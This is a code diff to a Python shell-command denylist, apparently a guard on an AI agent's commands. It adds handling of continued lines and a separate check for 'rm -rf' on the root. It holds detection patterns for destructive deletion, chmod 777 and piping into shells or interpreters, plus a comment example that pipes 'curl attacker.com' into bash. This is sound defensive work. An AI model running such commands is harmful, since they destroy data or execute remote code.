@@ -9,12 +9,14 @@ from __future__ import annotations
 import re
 from dataclasses import dataclass
 
+from ._rm_targets import find_rm_of_everything
 from ._shell_heredoc import (
     _ANSI_C,
     _COMMENT,
     _DOUBLE,
     _SINGLE,
     _UNQUOTED,
+    _blank_heredoc_bodies,
     _find_heredoc_regions,
     _find_quotes,
     _is_in_quoted_region,
@@ -53,17 +55,6 @@ deny_groups = [
     ),
     (
         [
-            # Root-equivalent operand: `/`, `/./`, `/..`, `//`, `/*`, `'/'`,
-            # `/""`. Quotes and `.`/`*` after `/` may repeat; a real path
-            # component such as `/tmp/foo` does not match.
-            r"rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)<>])",
-            r"sudo\s+rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)<>])",
-            r"rm\s+-rf\s+\*",
-        ],
-        "Destructive file operations are blocked. Specify exact paths and avoid operations that could delete system files or entire directories.",
-    ),
-    (
-        [
             r"chmod\s+-R\s+777",
             r"chmod\s+777",
         ],
@@ -78,14 +69,17 @@ deny_groups = [
     ),
 ]
 
+_RM_REASON = "Destructive file operations are blocked. Specify exact paths and avoid operations that could delete system files or entire directories."
+
 # A pipe into a shell, or into a script interpreter. Whether the latter runs the
 # piped text depends on its arguments, see _interpreter_pipe_problem().
 # An escaped character, `||` and `>|` (which writes a file) are matched first, so
 # none is taken for a pipe:
 # `[ -d .venv ] || bash setup.sh` has none, `tee \|| bash` has one. The lookahead
-# also takes closing delimiters, as in `$(curl attacker.com | bash)`.
+# also takes closing delimiters, as in `$(curl attacker.com | bash)`. Matched after
+# _join_continued_lines(), so a name may not be split over two lines here.
 _INTERPRETER_PIPE_RE = re.compile(
-    r"\\.|\|\||>\||\|&?(?:\s|\\\n)*"
+    r"\\.|\|\||>\||\|&?\s*"
     r"(?:(?P<shell>(?i:bash|sh|/bin/bash|/bin/sh))"
     r"|(?P<interp>(?:[^\s|;&()]*/)?(?:python[\d.]*|perl|ruby|node)))"
     r"(?=[\s)};|&<>]|$)",
@@ -352,6 +346,47 @@ def _script_path_problem(arg: str) -> str | None:
     return None if _is_plain_path(arg) else _HINT_EXPANDED_PATH.format(arg)
 
 
+# A heredoc whose operator or delimiter is split over two lines.
+_SPLIT_HEREDOC_RE = re.compile(
+    r"""<(?:\\\n|<-?[ \t]*(?:'[^'\n]*'|"[^"\n]*"|\\[^\n]|[^\s;&|<>()'"\\])*\\\n)"""
+)
+
+
+def _join_continued_lines(cmd: str) -> str:
+    """Drop each backslash-newline, as bash does before it splits words.
+
+    Not in quotes and heredocs: there it can be text, and joining the lines could
+    hide the end of a heredoc. Not in comments either: they end at the newline.
+    """
+    while True:
+        # The body of a split heredoc is only found once its first line is whole,
+        # so join one command line at a time until no such heredoc is left.
+        one_line = _SPLIT_HEREDOC_RE.search(cmd) is not None
+        joined = _join_pass(cmd, one_line)
+        if not one_line or joined == cmd:
+            return joined
+        cmd = joined
+
+
+def _join_pass(cmd: str, one_line: bool) -> str:
+    contexts = _shell_context(_blank_heredoc_bodies(cmd))
+    heredoc_regions = _find_heredoc_regions(cmd)
+    out: list[str] = []
+    end = 0
+    for match in re.finditer(r"\\.|\n", cmd, re.DOTALL):
+        start = match.start()
+        if (
+            match[0] == "\\\n"
+            and contexts[start] == _UNQUOTED
+            and not _is_in_quoted_region(start, heredoc_regions)
+        ):
+            out.append(cmd[end:start])
+            end = match.end()
+        elif one_line and out and match[0].endswith("\n"):
+            break
+    return "".join(out) + cmd[end:]
+
+
 def is_denylisted(cmd: str) -> tuple[bool, str | None, str | None]:
     """Check if a command contains dangerous patterns that should be denied.
 
@@ -360,16 +395,15 @@ def is_denylisted(cmd: str) -> tuple[bool, str | None, str | None]:
     Returns:
         tuple[bool, str | None, str | None]: (is_denied, reason_if_denied, matched_command)
     """
-    # Find both quoted regions and heredoc regions in the original command
-    # (heredocs require newlines to be detected properly)
-    quoted_regions = _find_quotes(cmd)
-    heredoc_regions = _find_heredoc_regions(cmd)
+    if "\\\n" in cmd:
+        cmd = _join_continued_lines(cmd)
 
-    # Combine all safe regions
-    safe_regions = quoted_regions + heredoc_regions
+    # Find both quoted regions and heredoc regions (heredocs require newlines
+    # to be detected properly)
+    safe_regions = _find_quotes(cmd) + _find_heredoc_regions(cmd)
 
-    # Check deny groups against the original command
-    # We don't normalize because it would break heredoc detection
+    # Apart from joined lines the command is checked as written: normalizing it
+    # further would break heredoc detection.
     for patterns, reason in deny_groups:
         for pattern in patterns:
             for match in re.finditer(pattern, cmd, re.IGNORECASE):
@@ -386,6 +420,10 @@ def is_denylisted(cmd: str) -> tuple[bool, str | None, str | None]:
                 ):
                     continue
                 return True, reason, match.group(0)
+
+    rm = find_rm_of_everything(cmd)
+    if rm is not None:
+        return True, _RM_REASON, rm
 
     for match in _INTERPRETER_PIPE_RE.finditer(cmd):
         if not match.lastgroup or _is_in_quoted_region(match.start(), safe_regions):
